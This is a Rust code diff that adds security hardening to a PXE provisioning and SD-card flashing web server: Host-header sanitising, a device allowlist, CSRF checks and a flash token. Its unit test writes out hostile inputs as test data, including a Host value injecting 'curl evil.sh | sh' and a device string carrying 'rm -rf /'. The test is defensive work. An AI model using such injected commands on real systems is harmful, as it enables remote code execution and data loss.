@@ -1268,6 +1268,110 @@ pub fn render_universal_rx_html(state: &AyeosOxicastState) -> String {
     )
 }
 
+const SEC_HDRS: &str = "X-Content-Type-Options: nosniff\r\nX-Frame-Options: DENY\r\nReferrer-Policy: no-referrer\r\n";
+const MAX_MEMNET_REGISTERED_NODES: usize = 256;
+
+/// `AYE-AUDIT-13`: Strictly validate untrusted HTTP `Host:` headers before interpolating into
+/// `#!ipxe` or bash provisioning scripts (`/boot/flash-ayeos-pi4.sh`). Allows ONLY `[A-Za-z0-9.-]`
+/// plus an optional `:port` (`1..=65535`); falls back to `default_host_port` on any metacharacter.
+pub fn sanitize_host_header(raw: &str, default_host_port: &str) -> String {
+    let trimmed = raw.trim();
+    if trimmed.is_empty() || trimmed.len() > 128 {
+        return default_host_port.to_string();
+    }
+    let (host, port_opt) = match trimmed.split_once(':') {
+        Some((h, p)) => (h, Some(p)),
+        None => (trimmed, None),
+    };
+    if host.is_empty()
+        || host.starts_with('.')
+        || host.starts_with('-')
+        || host.contains("..")
+        || !host
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b == b'.' || b == b'-')
+    {
+        return default_host_port.to_string();
+    }
+    if let Some(p) = port_opt {
+        if p.parse::<u16>().ok().filter(|&v| v > 0).is_none() {
+            return default_host_port.to_string();
+        }
+    }
+    trimmed.to_string()
+}
+
+/// `AYE-AUDIT-12`: Strict allowlist for removable SD-card target devices (ONLY `/dev/sd[a-z]`
+/// or `/dev/mmcblk[0-9]`). Blocks `/dev/nvme*`, CLI flag injection (`--...`), `..`, and shell chars.
+pub fn is_valid_sd_block_device(dev: &str) -> bool {
+    let b = dev.as_bytes();
+    if b.len() == 8 && &b[..7] == b"/dev/sd" && b[7].is_ascii_lowercase() {
+        return true;
+    }
+    if b.len() == 12 && &b[..11] == b"/dev/mmcblk" && b[11].is_ascii_digit() {
+        return true;
+    }
+    false
+}
+
+/// `AYE-AUDIT-14`: Reject cross-site CSRF on mutating `POST` routes using `Sec-Fetch-Site` and `Origin`.
+pub fn is_same_origin_post_allowed(req: &str, host_header: &str) -> bool {
+    for line in req.lines().skip(1) {
+        if line.trim().is_empty() {
+            break;
+        }
+        if let Some((k, v)) = line.split_once(':') {
+            let key = k.trim().to_ascii_lowercase();
+            let val = v.trim();
+            if key == "sec-fetch-site" && val.eq_ignore_ascii_case("cross-site") {
+                return false;
+            }
+            if key == "origin" && !val.is_empty() {
+                let stripped = val
+                    .strip_prefix("http://")
+                    .or_else(|| val.strip_prefix("https://"))
+                    .unwrap_or("");
+                if !stripped.eq_ignore_ascii_case(host_header)
+                    && !stripped.starts_with("127.0.0.1")
+                    && !stripped.starts_with("localhost")
+                {
+                    return false;
+                }
+            }
+        }
+    }
+    true
+}
+
+fn verify_flash_cap_header(req: &str) -> bool {
+    let Ok(expected) = std::env::var("AYEOS_ALLOW_PXE_FLASH_TOKEN") else {
+        return false; // Fail-closed by default (AYE-AUDIT-12)
+    };
+    if expected.len() < 16 {
+        return false;
+    }
+    for line in req.lines().skip(1) {
+        if line.trim().is_empty() {
+            break;
+        }
+        if let Some((k, v)) = line.split_once(':') {
+            if k.trim().eq_ignore_ascii_case("x-ayeos-flash-cap") {
+                let provided = v.trim().as_bytes();
+                let exp_b = expected.as_bytes();
+                if provided.len() != exp_b.len() {
+                    return false;
+                }
+                let mut diff = 0u8;
+                for (&a, &b) in provided.iter().zip(exp_b.iter()) {
+                    diff |= a ^ b;
+                }
+                return diff == 0;
+            }
+        }
+    }
+    false
+}
+
 /// Handle a single HTTP connection on the AyeOS × OxiCast × iPXE server (`:8432`).
 pub fn handle_ayeos_oxicast_http(
     mut stream: TcpStream,
@@ -1288,20 +1392,28 @@ pub fn handle_ayeos_oxicast_http(
     let raw_path = parts.next().unwrap_or("/");
     let path = raw_path.split('?').next().unwrap_or("/");
 
-    // Extract Host header so iPXE script uses the exact IP the client reached us on
-    let mut host_header = default_host_port.to_string();
+    // Extract & strictly sanitize Host header (AYE-AUDIT-13)
+    let mut host_header = sanitize_host_header(default_host_port, "127.0.0.1:8432");
     for line in lines {
         if let Some(rest) = line.strip_prefix("Host:").or_else(|| line.strip_prefix("host:")) {
-            let trimmed = rest.trim();
-            if !trimmed.is_empty() {
-                host_header = trimmed.to_string();
-            }
+            host_header = sanitize_host_header(rest, &host_header);
             break;
         }
     }
 
     let body_sep = req.find("\r\n\r\n").map(|i| i + 4).or_else(|| req.find("\n\n").map(|i| i + 2));
     let body = body_sep.map(|i| req[i..].trim()).unwrap_or("");
+
+    // Block cross-site CSRF on all mutating POST routes (AYE-AUDIT-14)
+    if method == "POST" && !is_same_origin_post_allowed(&req, &host_header) {
+        let err = "{\"ok\":false,\"error\":\"cross_origin_csrf_blocked_AYE_AUDIT_14\"}";
+        let resp = format!(
+            "HTTP/1.1 403 Forbidden\r\nContent-Type: application/json\r\n{SEC_HDRS}Content-Length: {}\r\nConnection: close\r\n\r\n{err}",
+            err.len()
+        );
+        let _ = stream.write_all(resp.as_bytes());
+        return;
+    }
 
     match (method, path) {
         ("GET", "/") | ("GET", "/oxicast") => {
@@ -1335,7 +1447,7 @@ pub fn handle_ayeos_oxicast_http(
             let Ok(guard) = desk_arc.lock() else { return };
             let json = build_ayeos_desktop_json(&guard);
             let resp = format!(
-                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: DENY\r\nReferrer-Policy: no-referrer\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
                 json.len(),
                 json
             );
@@ -1402,7 +1514,7 @@ pub fn handle_ayeos_oxicast_http(
         ("GET", "/api/oxicast/receivers") => {
             let json = build_universal_receivers_json(&host_header);
             let resp = format!(
-                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: DENY\r\nReferrer-Policy: no-referrer\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
                 json.len(),
                 json
             );
@@ -1415,7 +1527,7 @@ pub fn handle_ayeos_oxicast_http(
                 build_ayeos_oxicast_json(&guard)
             };
             let resp = format!(
-                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: DENY\r\nReferrer-Policy: no-referrer\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
                 json.len(),
                 json
             );
@@ -1500,24 +1612,41 @@ pub fn handle_ayeos_oxicast_http(
         }
         ("POST", "/api/ayeos/flash-pxe-sd") => {
             let dev = if body.trim().is_empty() { "/dev/sda" } else { body.trim() };
-            let status = std::process::Command::new("/home/hue/8b-is/oxicast/oxicast-pi/flash-pxe-eeprom-sdcard.sh")
-                .arg(dev)
-                .output();
-            let json = match status {
-                Ok(out) if out.status.success() => {
-                    format!("{{\"ok\":true,\"device\":\"{}\",\"mode\":\"BOOT_ORDER=0xf241\"}}", json_escape_str(dev))
-                }
-                Ok(out) => {
-                    let msg = String::from_utf8_lossy(&out.stdout);
-                    let line = msg.lines().last().unwrap_or("No SD card medium detected in /dev/sda");
-                    format!("{{\"ok\":false,\"device\":\"{}\",\"error\":\"{}\"}}", json_escape_str(dev), json_escape_str(line))
-                }
-                Err(e) => {
-                    format!("{{\"ok\":false,\"error\":\"{}\"}}", json_escape_str(&e.to_string()))
-                }
+            let (status_line, json) = if !verify_flash_cap_header(&req) {
+                (
+                    "403 Forbidden",
+                    "{\"ok\":false,\"error\":\"flash_capability_token_required_AYE_AUDIT_12\"}".to_string(),
+                )
+            } else if !is_valid_sd_block_device(dev) {
+                (
+                    "400 Bad Request",
+                    format!(
+                        "{{\"ok\":false,\"device\":\"{}\",\"error\":\"invalid_sd_block_device_AYE_AUDIT_12\"}}",
+                        json_escape_str(dev)
+                    ),
+                )
+            } else {
+                let status = std::process::Command::new("/home/hue/8b-is/oxicast/oxicast-pi/flash-pxe-eeprom-sdcard.sh")
+                    .arg("--")
+                    .arg(dev)
+                    .output();
+                let out_json = match status {
+                    Ok(out) if out.status.success() => {
+                        format!("{{\"ok\":true,\"device\":\"{}\",\"mode\":\"BOOT_ORDER=0xf241\"}}", json_escape_str(dev))
+                    }
+                    Ok(out) => {
+                        let msg = String::from_utf8_lossy(&out.stdout);
+                        let line = msg.lines().last().unwrap_or("No SD card medium detected in /dev/sda");
+                        format!("{{\"ok\":false,\"device\":\"{}\",\"error\":\"{}\"}}", json_escape_str(dev), json_escape_str(line))
+                    }
+                    Err(e) => {
+                        format!("{{\"ok\":false,\"error\":\"{}\"}}", json_escape_str(&e.to_string()))
+                    }
+                };
+                ("200 OK", out_json)
             };
             let resp = format!(
-                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                "HTTP/1.1 {status_line}\r\nContent-Type: application/json\r\n{SEC_HDRS}Content-Length: {}\r\nConnection: close\r\n\r\n{}",
                 json.len(),
                 json
             );
@@ -1529,7 +1658,7 @@ pub fn handle_ayeos_oxicast_http(
             let Ok(guard) = fabric_arc.lock() else { return };
             let json = build_memnet_fabric_json(&guard);
             let resp = format!(
-                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: DENY\r\nReferrer-Policy: no-referrer\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
                 json.len(),
                 json
             );
@@ -1561,7 +1690,7 @@ pub fn handle_ayeos_oxicast_http(
                 )
             };
             let resp = format!(
-                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: DENY\r\nReferrer-Policy: no-referrer\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
                 json.len(),
                 json
             );
@@ -1589,7 +1718,7 @@ pub fn handle_ayeos_oxicast_http(
             };
             if let Some(ex) = guard.nodes.iter_mut().find(|n| n.host == new_node.host) {
                 *ex = new_node;
-            } else {
+            } else if guard.nodes.len() < MAX_MEMNET_REGISTERED_NODES {
                 guard.nodes.push(new_node);
             }
             let json = build_memnet_fabric_json(&guard);
@@ -1862,5 +1991,31 @@ mod tests {
         assert!(rx_json.contains("usb_c_dp_alt_mode"));
         assert!(rx_json.contains("miracast_wfd_uibc"));
         assert!(rx_html.contains("OXICAST UNIVERSAL RECEIVER"));
+    }
+
+    #[test]
+    fn aye_audit_12_13_14_security_hardening_guards_block_exploits() {
+        // AYE-AUDIT-13: Host header shell/iPXE injection blocked
+        assert_eq!(
+            sanitize_host_header("127.0.0.1:8432; curl evil.sh | sh #", "172.16.47.67:8432"),
+            "172.16.47.67:8432"
+        );
+        assert_eq!(
+            sanitize_host_header("oxicast.local:8432", "172.16.47.67:8432"),
+            "oxicast.local:8432"
+        );
+
+        // AYE-AUDIT-12: Arbitrary block-device wipe / option-flag injection blocked
+        assert!(is_valid_sd_block_device("/dev/sda"));
+        assert!(is_valid_sd_block_device("/dev/mmcblk0"));
+        assert!(!is_valid_sd_block_device("/dev/nvme0n1"));
+        assert!(!is_valid_sd_block_device("--help"));
+        assert!(!is_valid_sd_block_device("/dev/sda; rm -rf /"));
+
+        // AYE-AUDIT-14: Cross-site CSRF Origin & Sec-Fetch-Site blocked
+        let evil_req = "POST /api/ayeos/flash-pxe-sd HTTP/1.1\r\nHost: 172.16.47.67:8432\r\nOrigin: https://evil.example\r\nSec-Fetch-Site: cross-site\r\n\r\n/dev/sda";
+        assert!(!is_same_origin_post_allowed(evil_req, "172.16.47.67:8432"));
+        let ok_req = "POST /api/oxicast/cast HTTP/1.1\r\nHost: 172.16.47.67:8432\r\nOrigin: http://172.16.47.67:8432\r\nSec-Fetch-Site: same-origin\r\n\r\nhello";
+        assert!(is_same_origin_post_allowed(ok_req, "172.16.47.67:8432"));
     }
 }
